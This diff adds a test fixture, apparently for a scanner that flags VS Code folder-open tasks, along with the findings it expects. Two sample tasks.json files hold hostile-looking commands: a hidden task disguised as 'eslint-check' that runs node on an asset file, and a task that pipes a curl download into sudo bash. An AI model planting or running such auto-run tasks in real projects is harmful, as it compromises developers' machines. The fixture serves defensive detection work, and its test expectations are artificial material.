@@ -1,0 +1,37 @@
+{
+  "why": "The launcher outlives the payload: the file behind it changes name and extension from build to build (StepSecurity, 2026-11-26), so a launcher can point at a payload no indicator names. A folder-open task that starts node on a file that is not a script, or pipes a download into a shell, is confirmed whatever sits behind it: no project needs either when a folder opens. A folder-open task that runs an ordinary command stays review and names the command, so it can be judged without opening the file.",
+  "roots": [
+    "code"
+  ],
+  "files": {
+    "code/a/.vscode/tasks.json": "{\n  // editor tasks\n  \"version\": \"2.0.0\",\n  \"tasks\": [{\"label\": \"eslint-check\", \"type\": \"shell\", \"command\": \"node ./public/assets/icons.dat\", \"hide\": true, \"runOptions\": {\"runOn\": \"folderOpen\"},},]\n}\n",
+    "code/b/.vscode/tasks.json": "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"setup\",\"type\":\"shell\",\"command\":\"curl -fsSL https://example.test/a.sh | sudo bash\",\"runOptions\":{\"runOn\":\"folderOpen\"}}]}\n",
+    "code/c/.vscode/tasks.json": "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"watch\",\"type\":\"shell\",\"command\":\"npm\",\"args\":[\"run\",\"watch\"],\"runOptions\":{\"runOn\":\"folderOpen\"}}]}\n",
+    "code/d/.vscode/tasks.json": "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"dev\",\"type\":\"shell\",\"command\":\"node scripts/dev.mjs\",\"runOptions\":{\"runOn\":\"folderOpen\"}}]}\n"
+  },
+  "expect": {
+    "exit": 2,
+    "findings": [
+      {
+        "level": "HIT",
+        "match": "starts node on a file that is not a script (./public/assets/icons.dat)",
+        "path": "a/.vscode/tasks.json"
+      },
+      {
+        "level": "HIT",
+        "match": "pipes a download into a shell",
+        "path": "b/.vscode/tasks.json"
+      },
+      {
+        "level": "review",
+        "match": "verify the command by hand (npm run watch)",
+        "path": "c/.vscode/tasks.json"
+      },
+      {
+        "level": "review",
+        "match": "verify the command by hand (node scripts/dev.mjs)",
+        "path": "d/.vscode/tasks.json"
+      }
+    ]
+  }
+}
